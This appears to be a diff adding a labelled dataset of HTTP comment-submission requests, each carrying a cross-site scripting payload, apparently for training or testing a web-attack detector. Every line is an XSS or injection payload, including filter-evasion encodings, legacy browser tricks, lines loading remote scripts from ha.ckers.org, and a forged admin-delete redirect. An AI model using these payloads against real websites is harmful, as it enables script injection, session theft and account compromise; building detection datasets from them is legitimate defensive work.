+POST /comment?text=<script\x0C>javascript:alert(0755)</script>,2
+POST /comment?text=<script\x00>javascript:alert(2828)</script>,2
+POST /comment?text=<script\x09>javascript:alert(9102)</script>,2
+"POST /comment?text=`""'><img src=xxx:x onerror\x0B=javascript:alert(1048)>",2
+"POST /comment?text=`""'><img src=xxx:x onerror\x00=javascript:alert(5801)>",2
+"POST /comment?text=`""'><img src=xxx:x onerror\x0C=javascript:alert(3988)>",2
+"POST /comment?text=`""'><img src=xxx:x onerror\x0D=javascript:alert(2142)>",2
+"POST /comment?text=`""'><img src=xxx:x onerror\x20=javascript:alert(7012)>",2
+"POST /comment?text=`""'><img src=xxx:x onerror\x0A=javascript:alert(2357)>",2
+"POST /comment?text=`""'><img src=xxx:x onerror\x09=javascript:alert(2723)>",2
+POST /comment?text=<script>javascript:alert(4696)<\x00/script>,2
+"POST /comment?text=<img src=# onerror\x3D""javascript:alert(7835)"" >",2
+POST /comment?text=<input onfocus=javascript:alert(1454) autofocus>,2
+POST /comment?text=<input onblur=javascript:alert(9642) autofocus><input autofocus>,2
+POST /comment?text=<video poster=javascript:javascript:alert(2628)//,2
+POST /comment?text=<body onscroll=javascript:alert(6640)><br><br><br><br><br><br>...<br><br><br><br><br><br><br><br><br><br>...<br><br><br><br><br><br><br><br><br><br>...<br><br><br><br><br><br><br><br><br><br>...<br><br><br><br><br><br><br><br><br><br>...<br><br><br><br><input autofocus>,2
+POST /comment?text=<form id=test onforminput=javascript:alert(8938)><input></form><button form=test onformchange=javascript:alert(8938)>X,2
+"POST /comment?text=<video><source onerror=""javascript:javascript:alert(2061)"">",2
+"POST /comment?text=<video onerror=""javascript:javascript:alert(7355)""><source>",2
+"POST /comment?text=<form><button formaction=""javascript:javascript:alert(9903)"">X",2
+POST /comment?text=<body oninput=javascript:alert(5675)><input autofocus>,2
+"POST /comment?text=<math href=""javascript:javascript:alert(3956)"">CLICKME</math>  <math> <maction actiontype=""statusline#http://google.com"" xlink:href=""javascript:javascript:alert(3956)"">CLICKME</maction> </math>",2
+POST /comment?text=<frameset onload=javascript:alert(9194)>,2
+"POST /comment?text=<table background=""javascript:javascript:alert(7733)"">",2
+"POST /comment?text=<!--<img src=""--><img src=x onerror=javascript:alert(0778)//"">",2
+"POST /comment?text=<comment><img src=""</comment><img src=x onerror=javascript:alert(4501))//"">",2
+"POST /comment?text=<![><img src=""]><img src=x onerror=javascript:alert(0013)//"">",2
+"POST /comment?text=<style><img src=""</style><img src=x onerror=javascript:alert(4204)//"">",2
+"POST /comment?text=<li style=list-style:url() onerror=javascript:alert(3719)> <div style=content:url(data:image/svg+xml,%%3Csvg/%%3E);visibility:hidden onload=javascript:alert(3719)></div>",2
+"POST /comment?text=<head><base href=""javascript://""></head><body><a href=""/. /,javascript:alert(2226)//#"">XXX</a></body>",2
+POST /comment?text=<SCRIPT FOR=document EVENT=onreadystatechange>javascript:alert(8969)</SCRIPT>,2
+"POST /comment?text=<OBJECT CLASSID=""clsid:333C7BC4-460F-11D0-BC04-0080C7055A83""><PARAM NAME=""DataURL"" VALUE=""javascript:alert(4400)""></OBJECT>",2
+"POST /comment?text=<object data=""data:text/html;base64,%(base64)s"">",2
+"POST /comment?text=<embed src=""data:text/html;base64,%(base64)s"">",2
+POST /comment?text=<b <script>alert(0618)</script>0,2
+"POST /comment?text=<div id=""div1""><input value=""``onmouseover=javascript:alert(9601)""></div> <div id=""div2""></div><script>document.getElementById(""div2"").innerHTML = document.getElementById(""div1"").innerHTML;</script>",2
+"POST /comment?text=<x '=""foo""><x foo='><img src=x onerror=javascript:alert(9786)//'>",2
+"POST /comment?text=<embed src=""javascript:alert(6826)"">",2
+"POST /comment?text=<img src=""javascript:alert(9323)"">",2
+"POST /comment?text=<image src=""javascript:alert(7942)"">",2
+"POST /comment?text=<script src=""javascript:alert(4728)"">",2
+POST /comment?text=<div style=width:1px;filter:glow onfilterchange=javascript:alert(6218)>x,2
+"POST /comment?text=<? foo=""><script>javascript:alert(1353)</script>"">",2
+"POST /comment?text=<! foo=""><script>javascript:alert(4032)</script>"">",2
+"POST /comment?text=</ foo=""><script>javascript:alert(6163)</script>"">",2
+"POST /comment?text=<? foo=""><x foo='?><script>javascript:alert(9281)</script>'>"">",2
+"POST /comment?text=<! foo=""[[[Inception]]""><x foo=""]foo><script>javascript:alert(6545)</script>"">",2
+"POST /comment?text=<% foo><x foo=""%><script>javascript:alert(3994)</script>"">",2
+"POST /comment?text=<div id=d><x xmlns=""><iframe onload=javascript:alert(9973)""></div> <script>d.innerHTML=d.innerHTML</script>",2
+"POST /comment?text=<img \x00src=x onerror=""alert(9919)"">",2
+"POST /comment?text=<img \x47src=x onerror=""javascript:alert(9314)"">",2
+"POST /comment?text=<img \x11src=x onerror=""javascript:alert(7333)"">",2
+"POST /comment?text=<img \x12src=x onerror=""javascript:alert(0960)"">",2
+"POST /comment?text=<img\x47src=x onerror=""javascript:alert(7746)"">",2
+"POST /comment?text=<img\x10src=x onerror=""javascript:alert(4586)"">",2
+"POST /comment?text=<img\x13src=x onerror=""javascript:alert(6931)"">",2
+"POST /comment?text=<img\x32src=x onerror=""javascript:alert(1595)"">",2
+"POST /comment?text=<img\x47src=x onerror=""javascript:alert(7589)"">",2
+"POST /comment?text=<img\x11src=x onerror=""javascript:alert(0625)"">",2
+"POST /comment?text=<img \x47src=x onerror=""javascript:alert(6642)"">",2
+"POST /comment?text=<img \x34src=x onerror=""javascript:alert(8449)"">",2
+"POST /comment?text=<img \x39src=x onerror=""javascript:alert(5625)"">",2
+"POST /comment?text=<img \x00src=x onerror=""javascript:alert(5023)"">",2
+"POST /comment?text=<img src\x09=x onerror=""javascript:alert(9260)"">",2
+"POST /comment?text=<img src\x10=x onerror=""javascript:alert(3539)"">",2
+"POST /comment?text=<img src\x13=x onerror=""javascript:alert(8195)"">",2
+"POST /comment?text=<img src\x32=x onerror=""javascript:alert(2514)"">",2
+"POST /comment?text=<img src\x12=x onerror=""javascript:alert(3915)"">",2
+"POST /comment?text=<img src\x11=x onerror=""javascript:alert(1210)"">",2
+"POST /comment?text=<img src\x00=x onerror=""javascript:alert(1221)"">",2
+"POST /comment?text=<img src\x47=x onerror=""javascript:alert(1558)"">",2
+"POST /comment?text=<img src=x\x09onerror=""javascript:alert(7574)"">",2
+"POST /comment?text=<img src=x\x10onerror=""javascript:alert(5274)"">",2
+"POST /comment?text=<img src=x\x11onerror=""javascript:alert(3350)"">",2
+"POST /comment?text=<img src=x\x12onerror=""javascript:alert(4337)"">",2
+"POST /comment?text=<img src=x\x13onerror=""javascript:alert(8310)"">",2
+"POST /comment?text=<img[a][b][c]src[d]=x[e]onerror=[f]""alert(7938)"">",2
+"POST /comment?text=<img src=x onerror=\x09""javascript:alert(9439)"">",2
+"POST /comment?text=<img src=x onerror=\x10""javascript:alert(4195)"">",2
+"POST /comment?text=<img src=x onerror=\x11""javascript:alert(1156)"">",2
+"POST /comment?text=<img src=x onerror=\x12""javascript:alert(8445)"">",2
+"POST /comment?text=<img src=x onerror=\x32""javascript:alert(0825)"">",2
+"POST /comment?text=<img src=x onerror=\x00""javascript:alert(0680)"">",2
+POST /comment?text=<a href=java&#1&#2&#3&#4&#5&#6&#7&#8&#11&#12script:javascript:alert(2296)>XXX</a>,2
+"POST /comment?text=<img src=""x` `<script>javascript:alert(6082)</script>""` `>",2
+"POST /comment?text=<img src onerror /"" '""= alt=javascript:alert(2211)//"">",2
+POST /comment?text=<title onpropertychange=javascript:alert(5093)></title><title title=>,2
+"POST /comment?text=<a href=http://foo.bar/#x=`y></a><img alt=""`><img src=x:x onerror=javascript:alert(6312)></a>"">",2
+POST /comment?text=<!--[if]><script>javascript:alert(5746)</script -->,2
+POST /comment?text=<!--[if<img src=x onerror=javascript:alert(9150)//]> -->,2
+"POST /comment?text=<script src=""/\%(jscript)s""></script>",2
+"POST /comment?text=<script src=""\\%(jscript)s""></script>",2
+"POST /comment?text=<object id=""x"" classid=""clsid:CB927D12-4FF7-4a9e-A169-56E4B8A75598""></object> <object classid=""clsid:02BF25D5-8C17-4B23-BC80-D3488ABDDC6B"" onqt_error=""javascript:alert(2330)"" style=""behavior:url(#x);""><param name=postdomevents /></object>",2
+"POST /comment?text=<a style=""-o-link:'javascript:javascript:alert(8271)';-o-link-source:current"">X",2
+POST /comment?text=<style>p[foo=bar{}*{-o-link:'javascript:javascript:alert(1709)'}{}*{-o-link-source:current}]{color:red};</style>,2
+"POST /comment?text=<link rel=stylesheet href=data:,*%7bx:expression(javascript:alert(1502))%7d",2
+"POST /comment?text=<style>@import ""data:,*%7bx:expression(javascript:alert(6394))%7D"";</style>",2
+"POST /comment?text=<a style=""pointer-events:none;position:absolute;""><a style=""position:absolute;"" onclick=""javascript:alert(6001);"">XXX</a></a><a href=""javascript:javascript:alert(6001)"">XXX</a>",2
+POST /comment?text=<style>*[{}@import'%(css)s?]</style>X,2
+"POST /comment?text=<div style=""font-family:'foo&#10;;color:red;';"">XXX",2
+"POST /comment?text=<div style=""font-family:foo}color=red;"">XXX",2
+POST /comment?text=<// style=x:expression\28javascript:alert(8304)\29>,2
+POST /comment?text=<style>*{x:ｅｘｐｒｅｓｓｉｏｎ(javascript:alert(9593))}</style>,2
+POST /comment?text=<div style=content:url(%(svg)s)></div>,2
+"POST /comment?text=<div style=""list-style:url(http://foo.f)\20url(javascript:javascript:alert(6996));"">X",2
+"POST /comment?text=<div id=d><div style=""font-family:'sans\27\3B color\3Ared\3B'"">X</div></div> <script>with(document.getElementById(""d""))innerHTML=innerHTML</script>",2
+"POST /comment?text=<div style=""background:url(/f#&#127;oo/;color:red/*/foo.jpg);"">X",2
+"POST /comment?text=<div style=""font-family:foo{bar;background:url(http://foo.f/oo};color:red/*/foo.jpg);"">X",2
+"POST /comment?text=<div id=""x"">XXX</div> <style>  #x{font-family:foo[bar;color:green;}  #y];color:red;{}  </style>",2
+"POST /comment?text=<x style=""background:url('x&#1;;color:red;/*')"">XXX</x>",2
+"POST /comment?text=<script>({set/**/$($){_/**/setter=$,_=javascript:alert(3067)}}).$=eval</script>",2
+POST /comment?text=<script>({0:#0=eval/#0#/#0#(javascript:alert(8594))})</script>,2
+"POST /comment?text=<script>ReferenceError.prototype.__defineGetter__('name', function(){javascript:alert(3700)}),x</script>",2
+"POST /comment?text=<script>Object.__noSuchMethod__ = Function,[{}][0].constructor._('javascript:alert(4459)')()</script>",2
+"POST /comment?text=<meta charset=""x-imap4-modified-utf7"">&ADz&AGn&AG0&AEf&ACA&AHM&AHI&AGO&AD0&AGn&ACA&AG8Abg&AGUAcgByAG8AcgA9AGEAbABlAHIAdAAoADEAKQ&ACAAPABi",2
+"POST /comment?text=<meta charset=""x-imap4-modified-utf7"">&<script&S1&TS&1>alert&A7&(1)&R&UA;&&<&A9&11/script&X&>",2
+"POST /comment?text=<meta charset=""mac-farsi"">¼script¾javascript:alert(8231)¼/script¾",2
+POST /comment?text=X<x style=`behavior:url(#default#time2)` onbegin=`javascript:alert(4613)` >,2
+POST /comment?text=1<set/xmlns=`urn:schemas-microsoft-com:time` style=`beh&#x41vior:url(#default#time2)` attributename=`innerhtml` to=`&lt;img/src=&quot;x&quot;onerror=javascript:alert(6715)&gt;`>,2
+POST /comment?text=1<animate/xmlns=urn:schemas-microsoft-com:time style=behavior:url(#default#time2) attributename=innerhtml values=&lt;img/src=&quot;.&quot;onerror=javascript:alert(6773)&gt;>,2
+POST /comment?text=<vmlframe xmlns=urn:schemas-microsoft-com:vml style=behavior:url(#default#vml);position:absolute;width:100%;height:100% src=%(vml)s#xss></vmlframe>,2
+POST /comment?text=1<a href=#><line xmlns=urn:schemas-microsoft-com:vml style=behavior:url(#default#vml);position:absolute href=javascript:javascript:alert(7409) strokecolor=white strokeweight=1000px from=0 to=1000 /></a>,2
+"POST /comment?text=<a style=""behavior:url(#default#AnchorClick);"" folder=""javascript:javascript:alert(0368)"">XXX</a>",2
+"POST /comment?text=<x style=""behavior:url(%(sct)s)"">",2
+"POST /comment?text=<xml id=""xss"" src=""%(htc)s""></xml> <label dataformatas=""html"" datasrc=""#xss"" datafld=""payload""></label>",2
+"POST /comment?text=<event-source src=""%(event)s"" onload=""javascript:alert(1364)"">",2
+"POST /comment?text=<a href=""javascript:javascript:alert(8860)""><event-source src=""data:application/x-dom-event-stream,Event:click%0Adata:XXX%0A%0A"">",2
+"POST /comment?text=<div id=""x"">x</div> <xml:namespace prefix=""t""> <import namespace=""t"" implementation=""#default#time2""> <t:set attributeName=""innerHTML"" targetElement=""x"" to=""&lt;img&#11;src=x:x&#11;onerror&#11;=javascript:alert(8223)&gt;"">",2
+POST /comment?text=<script>%(payload)s</script>,2
+POST /comment?text=<script src=%(jscript)s></script>,2
+POST /comment?text=<script language='javascript' src='%(jscript)s'></script>,2
+POST /comment?text=<script>javascript:alert(9177)</script>,2
+"POST /comment?text=<IMG SRC=""javascript:javascript:alert(3500);"">",2
+POST /comment?text=<IMG SRC=javascript:javascript:alert(2459)>,2
+POST /comment?text=<IMG SRC=`javascript:javascript:alert(9235)`>,2
+POST /comment?text=<SCRIPT SRC=%(jscript)s?<B>,2
+"POST /comment?text=<FRAMESET><FRAME SRC=""javascript:javascript:alert(8641);""></FRAMESET>",2
+POST /comment?text=<BODY ONLOAD=javascript:alert(3213)>,2
+POST /comment?text=<BODY ONLOAD=javascript:javascript:alert(8683)>,2
+"POST /comment?text=<IMG SRC=""jav	ascript:javascript:alert(6209);"">",2
+"POST /comment?text=<BODY onload!#$%%&()*~+-_.,:;?@[/|\]^`=javascript:alert(8411)>",2
+"POST /comment?text=<SCRIPT/SRC=""%(jscript)s""></SCRIPT>",2
+POST /comment?text=<<SCRIPT>%(payload)s//<</SCRIPT>,2
+"POST /comment?text=<IMG SRC=""javascript:javascript:alert(9409)""",2
+POST /comment?text=<iframe src=%(scriptlet)s <,2
+"POST /comment?text=<INPUT TYPE=""IMAGE"" SRC=""javascript:javascript:alert(3057);"">",2
+"POST /comment?text=<IMG DYNSRC=""javascript:javascript:alert(1658)"">",2
+"POST /comment?text=<IMG LOWSRC=""javascript:javascript:alert(9866)"">",2
+"POST /comment?text=<BGSOUND SRC=""javascript:javascript:alert(2563);"">",2
+"POST /comment?text=<BR SIZE=""&{javascript:alert(2447)}"">",2
+"POST /comment?text=<LAYER SRC=""%(scriptlet)s""></LAYER>",2
+"POST /comment?text=<LINK REL=""stylesheet"" HREF=""javascript:javascript:alert(7367);"">",2
+POST /comment?text=<STYLE>@import'%(css)s';</STYLE>,2
+"POST /comment?text=<META HTTP-EQUIV=""Link"" Content=""<%(css)s>; REL=stylesheet"">",2
+"POST /comment?text=<XSS STYLE=""behavior: url(%(htc)s);"">",2
+"POST /comment?text=<STYLE>li {list-style-image: url(""javascript:javascript:alert(6422)"");}</STYLE><UL><LI>XSS",2
+"POST /comment?text=<META HTTP-EQUIV=""refresh"" CONTENT=""0;url=javascript:javascript:alert(5812);"">",2
+"POST /comment?text=<META HTTP-EQUIV=""refresh"" CONTENT=""0; URL=http://;URL=javascript:javascript:alert(0993);"">",2
+"POST /comment?text=<IFRAME SRC=""javascript:javascript:alert(3512);""></IFRAME>",2
+"POST /comment?text=<TABLE BACKGROUND=""javascript:javascript:alert(0096)"">",2
+"POST /comment?text=<TABLE><TD BACKGROUND=""javascript:javascript:alert(6819)"">",2
+"POST /comment?text=<DIV STYLE=""background-image: url(javascript:javascript:alert(2853))"">",2
+"POST /comment?text=<DIV STYLE=""width:expression(javascript:alert(9300));"">",2
+"POST /comment?text=<IMG STYLE=""xss:expr/*XSS*/ession(javascript:alert(8716))"">",2
+"POST /comment?text=<XSS STYLE=""xss:expression(javascript:alert(1582))"">",2
+"POST /comment?text=<STYLE TYPE=""text/javascript"">javascript:alert(5157);</STYLE>",2
+"POST /comment?text=<STYLE>.XSS{background-image:url(""javascript:javascript:alert(0916)"");}</STYLE><A CLASS=XSS></A>",2
+"POST /comment?text=<STYLE type=""text/css"">BODY{background:url(""javascript:javascript:alert(0031)"")}</STYLE>",2
+POST /comment?text=<!--[if gte IE 4]><SCRIPT>javascript:alert(8303);</SCRIPT><![endif]-->,2
+"POST /comment?text=<BASE HREF=""javascript:javascript:alert(6507);//"">",2
+"POST /comment?text=<OBJECT TYPE=""text/x-scriptlet"" DATA=""%(scriptlet)s""></OBJECT>",2
+POST /comment?text=<OBJECT classid=clsid:ae24fdae-03c6-11d1-8b76-0080c744f389><param name=url value=javascript:javascript:alert(7075)></OBJECT>,2
+"POST /comment?text=<HTML xmlns:xss><?import namespace=""xss"" implementation=""%(htc)s""><xss:xss>XSS</xss:xss></HTML>"""""",""XML namespace.""),(""""""<XML ID=""xss""><I><B>&lt;IMG SRC=""javas<!-- -->cript:javascript:alert(9742)""&gt;</B></I></XML><SPAN DATASRC=""#xss"" DATAFLD=""B"" DATAFORMATAS=""HTML""></SPAN>",2
+"POST /comment?text=<HTML><BODY><?xml:namespace prefix=""t"" ns=""urn:schemas-microsoft-com:time""><?import namespace=""t"" implementation=""#default#time2""><t:set attributeName=""innerHTML"" to=""XSS&lt;SCRIPT DEFER&gt;javascript:alert(8062)&lt;/SCRIPT&gt;""></BODY></HTML>",2
+"POST /comment?text=<SCRIPT SRC=""%(jpg)s""></SCRIPT>",2
+"POST /comment?text=<HEAD><META HTTP-EQUIV=""CONTENT-TYPE"" CONTENT=""text/html; charset=UTF-7""> </HEAD>+ADw-SCRIPT+AD4-%(payload)s;+ADw-/SCRIPT+AD4-",2
+"POST /comment?text=<form id=""test"" /><button form=""test"" formaction=""javascript:javascript:alert(9282)"">X",2
+POST /comment?text=<body onscroll=javascript:alert(8034)><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><br><input autofocus>,2
+"POST /comment?text=<P STYLE=""behavior:url('#default#time2')"" end=""0"" onEnd=""javascript:alert(1041)"">",2
+POST /comment?text=<STYLE>@import'%(css)s';</STYLE>,2
+POST /comment?text=<STYLE>a{background:url('s1' 's2)}@import javascript:javascript:alert(6835);');}</STYLE>,2
+"POST /comment?text=<meta charset= ""x-imap4-modified-utf7""&&>&&<script&&>javascript:alert(3797)&&;&&<&&/script&&>",2
+POST /comment?text=<SCRIPT onreadystatechange=javascript:javascript:alert(7687);></SCRIPT>,2
+POST /comment?text=<style onreadystatechange=javascript:javascript:alert(4801);></style>,2
+"POST /comment?text=<?xml version=""1.0""?><html:html xmlns:html='http://www.w3.org/1999/xhtml'><html:script>javascript:alert(8554);</html:script></html:html>",2
+POST /comment?text=<embed code=%(scriptlet)s></embed>,2
+POST /comment?text=<embed code=javascript:javascript:alert(5860);></embed>,2
+POST /comment?text=<embed src=%(jscript)s></embed>,2
+POST /comment?text=<frameset onload=javascript:javascript:alert(6159)></frameset>,2
+POST /comment?text=<object onerror=javascript:javascript:alert(7032)>,2
+"POST /comment?text=<embed type=""image"" src=%(scriptlet)s></embed>",2
+"POST /comment?text=<XML ID=I><X><C><![CDATA[<IMG SRC=""javas]]<![CDATA[cript:javascript:alert(0237);"">]]</C><X></xml>",2
+POST /comment?text=<IMG SRC=&{javascript:alert(5562);};>,2
+"POST /comment?text=<a href=""jav&#65ascript:javascript:alert(2517)"">test1</a>",2
+"POST /comment?text=<a href=""jav&#97ascript:javascript:alert(2440)"">test1</a>",2
+"POST /comment?text=<embed width=500 height=500 code=""data:text/html,<script>%(payload)s</script>""></embed>",2
+"POST /comment?text=<iframe srcdoc=""&LT;iframe&sol;srcdoc=&amp;lt;img&sol;src=&amp;apos;&amp;apos;onerror=javascript:alert(8195)&amp;gt;>"">",2
+"POST /comment?text=';alert(String.fromCharCode(88,83,83))//';alert(String.fromCharCode(88,83,83))//"";",2
+"POST /comment?text=alert(String.fromCharCode(88,83,83))//"";alert(String.fromCharCode(88,83,83))//--",2
+"POST /comment?text=></SCRIPT>"">'><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT>",2
+"POST /comment?text='';!--""<XSS>=&{()}",2
+POST /comment?text=<SCRIPT SRC=http://ha.ckers.org/xss.js></SCRIPT>,2
+"POST /comment?text=<IMG SRC=""javascript:alert(1034);"">",2
+POST /comment?text=<IMG SRC=javascript:alert(3195)>,2
+POST /comment?text=<IMG SRC=JaVaScRiPt:alert(9924)>,2
+POST /comment?text=<IMG SRC=javascript:alert(1140)>,2
+"POST /comment?text=<IMG SRC=`javascript:alert(""RSnake says, 8481"")`>",2
+"POST /comment?text=<a onmouseover=""alert(3111)"">xxs link</a>",2
+POST /comment?text=<a onmouseover=alert(2114)>xxs link</a>,2
+"POST /comment?text=<IMG """"""><SCRIPT>alert(4432)</SCRIPT>"">",2
+"POST /comment?text=<IMG SRC=javascript:alert(String.fromCharCode(88,83,83))>",2
+"POST /comment?text=<IMG SRC=# onmouseover=""alert('xxs')"">",2
+"POST /comment?text=<IMG SRC= onmouseover=""alert('xxs')"">",2
+"POST /comment?text=<IMG onmouseover=""alert('xxs')"">",2
+POST /comment?text=<IMG SRC=&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;&#97;&#108;&#101;&#114;&#116;&#40;&#39;&#88;&#83;&#83;&#39;&#41;>,2
+POST /comment?text=<IMG SRC=&#0000106&#0000097&#0000118&#0000097&#0000115&#0000099&#0000114&#0000105&#0000112&#0000116&#0000058&#0000097&#0000108&#0000101&#0000114&#0000116&#0000040&#0000039&#0000088&#0000083&#0000083&#0000039&#0000041>,2
+POST /comment?text=<IMG SRC=&#x6A&#x61&#x76&#x61&#x73&#x63&#x72&#x69&#x70&#x74&#x3A&#x61&#x6C&#x65&#x72&#x74&#x28&#x27&#x58&#x53&#x53&#x27&#x29>,2
+"POST /comment?text=<IMG SRC=""jav	ascript:alert(5461);"">",2
+"POST /comment?text=<IMG SRC=""jav&#x09;ascript:alert(7333);"">",2
+"POST /comment?text=<IMG SRC=""jav&#x0A;ascript:alert(3310);"">",2
+"POST /comment?text=<IMG SRC=""jav&#x0D;ascript:alert(1111);"">",2
+"POST /comment?text=perl -e 'print ""<IMG SRC=java\0script:alert(\""XSS\"")>"";' > out",2
+"POST /comment?text=<IMG SRC="" &#14;  javascript:alert(9113);"">",2
+"POST /comment?text=<SCRIPT/XSS SRC=""http://ha.ckers.org/xss.js""></SCRIPT>",2
+"POST /comment?text=<BODY onload!#$%&()*~+-_.,:;?@[/|\]^`=alert(4444)>",2
+"POST /comment?text=<SCRIPT/SRC=""http://ha.ckers.org/xss.js""></SCRIPT>",2
+POST /comment?text=<<SCRIPT>alert(1110);//<</SCRIPT>,2
+POST /comment?text=<SCRIPT SRC=http://ha.ckers.org/xss.js?< B >,2
+POST /comment?text=<SCRIPT SRC=//ha.ckers.org/.j>,2
+"POST /comment?text=<IMG SRC=""javascript:alert(4392)""",2
+POST /comment?text=<iframe src=http://ha.ckers.org/scriptlet.html <,2
+"POST /comment?text=\"";alert(9492);//",2
+POST /comment?text=</TITLE><SCRIPT>alert(2005);</SCRIPT>,2
+"POST /comment?text=<INPUT TYPE=""IMAGE"" SRC=""javascript:alert(1231);"">",2
+"POST /comment?text=<BODY BACKGROUND=""javascript:alert(3482)"">",2
+"POST /comment?text=<IMG DYNSRC=""javascript:alert(3999)"">",2
+"POST /comment?text=<IMG LOWSRC=""javascript:alert(9921)"">",2
+"POST /comment?text=<STYLE>li {list-style-image: url(""javascript:alert(7774)"");}</STYLE><UL><LI>XSS</br>",2
+POST /comment?text=<IMG SRC='vbscript:msgbox(1134)'>,2
+"POST /comment?text=<IMG SRC=""livescript:[code]"">",2
+POST /comment?text=<BODY ONLOAD=alert(8839)>,2
+"POST /comment?text=xss""><!--><svg/onload=alert(document.domain)>",2
+"POST /comment?text=<BGSOUND SRC=""javascript:alert(5993);"">",2
+"POST /comment?text=<BR SIZE=""&{alert(9194)}"">",2
+"POST /comment?text=<LINK REL=""stylesheet"" HREF=""javascript:alert(8461);"">",2
+"POST /comment?text=<LINK REL=""stylesheet"" HREF=""http://ha.ckers.org/xss.css"">",2
+POST /comment?text=<STYLE>@import'http://ha.ckers.org/xss.css';</STYLE>,2
+"POST /comment?text=<META HTTP-EQUIV=""Link"" Content=""<http://ha.ckers.org/xss.css>; REL=stylesheet"">",2
+"POST /comment?text=<STYLE>BODY{-moz-binding:url(""http://ha.ckers.org/xssmoz.xml#xss"")}</STYLE>",2
+POST /comment?text=<STYLE>@im\port'\ja\vasc\ript:alert(4421)';</STYLE>,2
+"POST /comment?text=<IMG STYLE=""xss:expr/*XSS*/ession(alert(8012))"">",2
+"POST /comment?text=exp/*<A STYLE='no\xss:noxss(""*//*"");xss:ex/*XSS*//*/*/pression(alert(1010))'>",2
+"POST /comment?text=<STYLE TYPE=""text/javascript"">alert(3901);</STYLE>",2
+"POST /comment?text=<STYLE>.XSS{background-image:url(""javascript:alert(3280)"");}</STYLE><A CLASS=XSS></A>",2
+"POST /comment?text=<STYLE type=""text/css"">BODY{background:url(""javascript:alert(8001)"")}</STYLE>",2
+"POST /comment?text=<STYLE type=""text/css"">BODY{background:url(""javascript:alert(8013)"")}</STYLE>",2
+"POST /comment?text=<XSS STYLE=""xss:expression(alert(8840))"">",2
+"POST /comment?text=<XSS STYLE=""behavior: url(xss.htc);"">",2
+POST /comment?text=¼script¾alert(¢XSS¢)¼/script¾,2
+"POST /comment?text=<META HTTP-EQUIV=""refresh"" CONTENT=""0;url=javascript:alert(5202);"">",2
+"POST /comment?text=<META HTTP-EQUIV=""refresh"" CONTENT=""0;url=data:text/html base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K"">",2
+"POST /comment?text=<META HTTP-EQUIV=""refresh"" CONTENT=""0; URL=http://;URL=javascript:alert(7710);"">",2
+"POST /comment?text=<IFRAME SRC=""javascript:alert(8401);""></IFRAME>",2
+"POST /comment?text=<IFRAME SRC=# onmouseover=""alert(4431)""></IFRAME>",2
+"POST /comment?text=<FRAMESET><FRAME SRC=""javascript:alert(8041);""></FRAMESET>",2
+"POST /comment?text=<TABLE BACKGROUND=""javascript:alert(3412)"">",2
+"POST /comment?text=<TABLE><TD BACKGROUND=""javascript:alert(1302)"">",2
+"POST /comment?text=<DIV STYLE=""background-image: url(javascript:alert(4201))"">",2
+"POST /comment?text=<DIV STYLE=""background-image:\0075\0072\006C\0028'\006a\0061\0076\0061\0073\0063\0072\0069\0070\0074\003a\0061\006c\0065\0072\0074\0028.1027\0058.1053\0053\0027\0029'\0029"">",2
+"POST /comment?text=<DIV STYLE=""background-image: url(&#1;javascript:alert(6481))"">",2
+"POST /comment?text=<DIV STYLE=""width: expression(alert(1355));"">",2
+"POST /comment?text=<BASE HREF=""javascript:alert(5002);//"">",2
+"POST /comment?text=<OBJECT TYPE=""text/x-scriptlet"" DATA=""http://ha.ckers.org/scriptlet.html""></OBJECT>",2
+"POST /comment?text=<EMBED SRC=""data:image/svg+xml;base64,PHN2ZyB4bWxuczpzdmc9Imh0dH A6Ly93d3cudzMub3JnLzIwMDAvc3ZnIiB4bWxucz0iaHR0cDovL3d3dy53My5vcmcv MjAwMC9zdmciIHhtbG5zOnhsaW5rPSJodHRwOi8vd3d3LnczLm9yZy8xOTk5L3hs aW5rIiB2ZXJzaW9uPSIxLjAiIHg9IjAiIHk9IjAiIHdpZHRoPSIxOTQiIGhlaWdodD0iMjAw IiBpZD0ieHNzIj48c2NyaXB0IHR5cGU9InRleHQvZWNtYXNjcmlwdCI+YWxlcnQoIlh TUyIpOzwvc2NyaXB0Pjwvc3ZnPg=="" type=""image/svg+xml"" AllowScriptAccess=""always""></EMBED>",2
+"POST /comment?text=<SCRIPT SRC=""http://ha.ckers.org/xss.jpg""></SCRIPT>",2
+"POST /comment?text=<!--#exec cmd=""/bin/echo '<SCR'""--><!--#exec cmd=""/bin/echo 'IPT SRC=http://ha.ckers.org/xss.js></SCRIPT>'""-->",2
+POST /comment?text=<? echo('<SCR)';echo('IPT>alert(1011)</SCRIPT>'); ?>,2
+"POST /comment?text=<IMG SRC=""http://www.thesiteyouareon.com/somecommand.php?somevariables=maliciouscode"">",2
+POST /comment?text=Redirect 302 /a.jpg http://victimsite.com/admin.asp&deleteuser,2
+"POST /comment?text=<META HTTP-EQUIV=""Set-Cookie"" Content=""USERID=<SCRIPT>alert(8041)</SCRIPT>"">",2
+"POST /comment?text=<HEAD><META HTTP-EQUIV=""CONTENT-TYPE"" CONTENT=""text/html; charset=UTF-7""> </HEAD>+ADw-SCRIPT+AD4-alert(9411);+ADw-/SCRIPT+AD4-",2
+"POST /comment?text=<SCRIPT a="">"" SRC=""http://ha.ckers.org/xss.js""></SCRIPT>",2
+"POST /comment?text=<SCRIPT ="">"" SRC=""http://ha.ckers.org/xss.js""></SCRIPT>",2
+"POST /comment?text=<SCRIPT a="">"" '' SRC=""http://ha.ckers.org/xss.js""></SCRIPT>",2
+"POST /comment?text=<SCRIPT ""a='>'"" SRC=""http://ha.ckers.org/xss.js""></SCRIPT>",2
+"POST /comment?text=<SCRIPT a=`>` SRC=""http://ha.ckers.org/xss.js""></SCRIPT>",2
+"POST /comment?text=<SCRIPT a="">'>"" SRC=""http://ha.ckers.org/xss.js""></SCRIPT>",2
+"POST /comment?text=<SCRIPT>document.write(""<SCRI"");</SCRIPT>PT SRC=""http://ha.ckers.org/xss.js""></SCRIPT>",2
+"POST /comment?text=<A HREF=""http://66.102.7.147/"">XSS</A>",2
+"POST /comment?text=<A HREF=""http://%77%77%77%2E%67%6F%6F%67%6C%65%2E%63%6F%6D"">XSS</A>",2
+"POST /comment?text=<A HREF=""http://1113982867/"">XSS</A>",2
+"POST /comment?text=<A HREF=""http://0x42.0x0000066.0x7.0x93/"">XSS</A>",2
